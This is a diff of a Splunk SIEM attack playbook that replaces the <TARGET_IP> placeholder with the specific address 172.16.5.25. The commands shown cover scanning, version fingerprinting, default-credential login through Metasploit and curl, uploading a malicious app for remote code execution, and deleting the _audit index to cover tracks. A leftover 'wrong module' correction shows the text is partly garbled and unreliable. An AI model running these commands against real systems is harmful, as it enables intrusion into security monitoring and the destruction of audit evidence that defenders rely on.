@@ -23,10 +23,10 @@ Exploit Splunk's architecture to compromise the SIEM infrastructure. By abusing 
 
 ```bash
 # Comprehensive port and service scanning
-nmap -sV -p 8000,8089,9997 <TARGET_IP>
+nmap -sV -p 8000,8089,9997 172.16.5.25
 
 # AJP/Splunk-specific Nmap scripts
-nmap --script http-enum -p 8000 <TARGET_IP>
+nmap --script http-enum -p 8000 172.16.5.25
 ```
 
 ## Manual
@@ -35,13 +35,13 @@ nmap --script http-enum -p 8000 <TARGET_IP>
 
 ```bash
 # Method 1: REST API Version Check (Most Reliable)
-curl -s -k "http://<TARGET_IP>:8089/services/server/info" | grep -oP '<s:key name="version">\K[^<]+'
+curl -s -k "http://172.16.5.25:8089/services/server/info" | grep -oP '<s:key name="version">\K[^<]+'
 
 # Method 2: Web Interface Footer Analysis
-curl -s "http://<TARGET_IP>:8000/" | grep -oP 'Splunk \K[0-9.]+'
+curl -s "http://172.16.5.25:8000/" | grep -oP 'Splunk \K[0-9.]+'
 
 # Method 3: Free License Detection (Unauthenticated Access)
-curl -s "http://<TARGET_IP>:8000/en-US/app/launcher/home" | grep -q "Splunk" && echo "[!] CRITICAL: Unauthenticated access (Free License)!"
+curl -s "http://172.16.5.25:8000/en-US/app/launcher/home" | grep -q "Splunk" && echo "[!] CRITICAL: Unauthenticated access (Free License)!"
 ```
 
 > [!CHECK]  
@@ -98,7 +98,7 @@ curl -s "http://<TARGET_IP>:8000/en-US/app/launcher/home" | grep -q "Splunk" && 
 ### EXPLOIT
 ```bash
 # Directly access the management interface
-curl -s "http://<TARGET_IP>:8000/en-US/manager/search/apps/local"
+curl -s "http://172.16.5.25:8000/en-US/manager/search/apps/local"
 
 # Proceed directly to Attack Vector 3 (Malicious App Deployment)
 ```
@@ -117,7 +117,7 @@ msfconsole -q
 use auxiliary/scanner/http/tomcat_mgr_login # (Wait, wrong module, use splunk)
 # Correct module:
 use auxiliary/scanner/http/splunk_web_login
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set RPORT 8000
 set USERNAME admin
 set PASSWORD changeme
@@ -125,7 +125,7 @@ run
 
 # Manual cURL Authentication
 curl -c cookies.txt -d "username=admin&password=changeme" \
-  "http://<TARGET_IP>:8000/en-US/account/login"
+  "http://172.16.5.25:8000/en-US/account/login"
 ```
 
 ---
@@ -138,7 +138,7 @@ curl -c cookies.txt -d "username=admin&password=changeme" \
 ### CHECK
 Verify you can access the app installation page:
 ```bash
-curl -b cookies.txt "http://<TARGET_IP>:8000/en-US/manager/appinstall/_upload"
+curl -b cookies.txt "http://172.16.5.25:8000/en-US/manager/appinstall/_upload"
 ```
 
 ### EXPLOIT (Windows Target Example)
@@ -184,7 +184,7 @@ tar -czf splunk_rce.tar.gz splunk_rce/
 ```
 
 **Step 6: Upload via Web UI**
-1. Navigate to `http://<TARGET_IP>:8000/en-US/manager/search/apps/local`
+1. Navigate to `http://172.16.5.25:8000/en-US/manager/search/apps/local`
 2. Click **"Install app from file"**.
 3. Upload `splunk_rce.tar.gz` and click **Upload**.
 4. The app is automatically enabled, and the script executes within the `interval` (10 seconds).
@@ -253,7 +253,7 @@ rm /opt/splunk/etc/apps/splunk_rce.tar.gz
 rm -rf /opt/splunk/etc/apps/splunk_rce/
 
 # 3. Clear Splunk internal audit logs (requires admin access)
-curl -k -u admin:changeme "https://<TARGET_IP>:8089/services/search/jobs" \
+curl -k -u admin:changeme "https://172.16.5.25:8089/services/search/jobs" \
   -d search="| delete index=_audit" -X POST
 ```
 
